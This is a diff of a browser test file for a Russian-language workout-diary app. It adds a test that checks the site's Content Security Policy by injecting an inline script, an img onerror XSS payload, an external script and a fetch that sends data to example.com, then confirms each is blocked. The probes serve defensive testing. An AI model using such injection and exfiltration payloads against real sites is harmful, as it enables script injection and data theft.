@@ -31,16 +31,22 @@ async function open(t, options = {}) {
   const page = await context.newPage(), errors = [];
   page.setDefaultTimeout(10_000);
   page.on('pageerror', e => errors.push(e.message));
+  page.on('console', m => { if (/Content Security Policy/i.test(m.text())) errors.push(m.text()); });
   await page.goto(url);
   return { page, context, errors };
 }
 const button = (page, name) => page.getByRole('button', { name, exact: typeof name === 'string' });
 const saved = page => page.evaluate(k => JSON.parse(localStorage.getItem(k)), KEY);
 /* дневник пишется с задержкой 350 мс, поэтому ждём нужное состояние, а не время */
-const waitSaved = (page, check, arg) => page.waitForFunction(([k, src, a]) => {
-  const s = JSON.parse(localStorage.getItem(k) || 'null');
-  return !!s && new Function('s', 'a', 'return (' + src + ')(s, a)')(s, a);
-}, [KEY, check.toString(), arg]);
+const waitSaved = async (page, check, arg) => {
+  /* условие проверяем здесь, а не в странице: защита сайта запрещает ей собирать код из строк */
+  for (const end = Date.now() + 10_000; ;) {
+    const s = await saved(page);
+    if (s && check(s, arg)) return;
+    assert.ok(Date.now() < end, 'дневник не сохранился за 10 секунд');
+    await page.waitForTimeout(50);
+  }
+};
 const doneSets = state => Object.values(state.logs).flatMap(x => x.sets || []).filter(x => x.done && !x.wu);
 const enoughDone = (s, n) => Object.values(s.logs).flatMap(x => x.sets || []).filter(x => x.done && !x.wu).length === n;
 
@@ -131,4 +137,20 @@ test('без интернета приложение открывается с �
   await page.reload();
   await button(page, 'Начать тренировку').waitFor();
   assert.deepEqual(errors, []);
+});
+
+test('чужой код на сайте не выполняется', async t => {
+  const { page } = await open(t);
+  await button(page, 'Начать').waitFor();
+  const got = await page.evaluate(async () => {
+    const blocked = [], wait = ms => new Promise(ok => setTimeout(ok, ms));
+    document.addEventListener('securitypolicyviolation', e => blocked.push(e.effectiveDirective));
+    const inline = document.createElement('script'); inline.textContent = 'window.__evil = 1'; document.head.append(inline);
+    const box = document.createElement('div'); box.innerHTML = '<img src="/нет.png" onerror="window.__evil = 2">'; document.body.append(box);
+    const alien = document.createElement('script'); alien.src = 'https://example.com/x.js'; document.head.append(alien);
+    const sent = await fetch('https://example.com/?d=1', { mode: 'no-cors' }).then(() => true, () => false);
+    await wait(300);
+    return { evil: window.__evil, sent, blocked: [...new Set(blocked)].sort() };
+  });
+  assert.deepEqual(got, { evil: undefined, sent: false, blocked: ['connect-src', 'script-src-attr', 'script-src-elem'] });
 });
